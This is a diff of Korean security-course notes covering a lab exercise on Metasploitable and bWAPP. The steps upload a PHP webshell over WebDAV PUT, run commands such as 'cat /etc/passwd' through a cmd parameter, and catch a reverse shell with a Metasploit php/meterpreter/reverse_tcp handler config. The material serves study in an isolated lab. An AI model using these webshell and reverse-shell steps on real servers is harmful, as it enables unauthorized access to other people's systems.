-    - `http://192.168.189.129/dav/webshell.php`
-    - 텍스트 파일과 달리 접속하면 **서버가 PHP 코드를 실행**한다.
-
-![1797562705574](image/application_security/1797562705574.png)
-- 명령 실행: `cmd` 파라미터에 명령어를 넣어 전달한다.
-    - `http://192.168.189.129/dav/webshell.php?cmd=id`
-    - `cmd`에 넣은 명령어가 **대상 서버에서 실행**되고, 결과가 브라우저에 출력된다.
-    - `id`, `ls`, `cat /etc/passwd` 등으로 서버 내부 정보를 확인할 수 있다.
-
-#### 자동화 실습
-
-![1797568469343](image/application_security/1797568469343.png)
-- metasploitable 실행: sudo msfconsole -q
-
-![1797568529588](image/application_security/1797568529588.png)
-- PUT method 관련 검색
-
-![1797568568422](image/application_security/1797568568422.png)
-- 0번 사용
-- 명확하게 얘기하면 exploit이 있어야 공격 모듈인데, 앞에 scanner라고 써있다.
-
-![1797568673692](image/application_security/1797568673692.png)
-- 모듈이 어떤 것을 원하는지 옵션을 봐야 한다.
-- 채워야 할 값
-    - PATH(공격할 경로): `/dav`, 
-    - RHOSTS(공격할 대상): metasploitable
-
-![1797568837134](image/application_security/1797568837134.png)
-- 파일이 정상적으로 업로드 되었다.
-
-![1797568878844](image/application_security/1797568878844.png)
-- `http://192.168.189.129/dav/` 주소에 들어가면 `msf_http_put_test.txt` 파일이 업로드가 되었다.
-
-#### 수동 실습
-
-새로운 탭에서 실행
-
-![1797569239970](image/application_security/1797569239970.png)
-- reverse_tcp니까 metasploitable에서 실행해서 kali로 연결하는 것이다. 그래서 LHOST에 kali의 ip 주소가 들어간다.
-
-![1797569268133](image/application_security/1797569268133.png)
-- 파일 내용 확인
-
-- metasploit으로 업로드하기
-    - 첫 번째 탭으로 이동
-
-![1797569337326](image/application_security/1797569337326.png)
-- 옵션 확인
-
-![1797569439877](image/application_security/1797569439877.png)
-- reverse_shell.php 생성 경로 확인
-
-![1797569499295](image/application_security/1797569499295.png)
-
-![1797569549527](image/application_security/1797569549527.png)
-- 파일 이름 지정
-
-![1797569591884](image/application_security/1797569591884.png)
-- 옵션 설정 확인 > 공격 준비 완료
-
-![1797569650180](image/application_security/1797569650180.png)
-- 업로드 확인
-
-![1797569693822](image/application_security/1797569693822.png)
-- 뭐가 없다!
-
-![1797569876741](image/application_security/1797569876741.png)
-- 핸들러 실행하면 8888포트 열어놓고 기다림 > 실행하는 순간 웹 셸 연결
-
 
 ### **대응 방안**
 
@@ -3197,9 +3541,7 @@ dav라는 의심되는 경로가 존재한다. WebDAV 기능을 한다. WebDAV�
 
 #### **…**
 
-# 서버 설정 미흡 취약점
-
-연습 - 비박스 대상
+##### 서버 설정 미흡 취약점 실습: 비박스 대상
 
 1. 비박스 서버 대상으로 디렉터리 스캔
     - dirb 이용
@@ -3226,24 +3568,9 @@ dav라는 의심되는 경로가 존재한다. WebDAV 기능을 한다. WebDAV�
 ![1797575871597](image/application_security/1797575871597.png)
 - webshellbyij.php 실행
 
-
 7. 핸들러 실행
 
-**왜 핸들러가 필요한가**
-
-- webshellbyij.php는 리버스 셸이다. 실행되면 대상 서버가 거꾸로 칼리에게 접속을 걸어온다.
-- 그 걸려오는 연결을 받아줄 쪽(칼리)이 있어야 한다. 그게 핸들러다. 핸들러 = "들어오는 연결을 기다렸다가 받아서 셸 세션을 열어주는 대기 프로그램".
-- 핸들러가 없으면 대상이 접속하려 해도 받는 곳이 없어서 연결이 그냥 끊긴다 (connection refused).
-
-```
-use exploit/multi/handler
-set PAYLOAD php/meterpreter/reverse_tcp
-set LHOST 192.168.189.128     # 칼리 IP (연결을 받는 쪽)
-set LPORT 8888                # php 안에 적힌 포트와 똑같이
-exploit
-```
-
-# **부적절한 인증 및 인가**
+# 🔐 **부적절한 인증 및 인가**
 
 ## **부적절한 인증 및 인가**
 
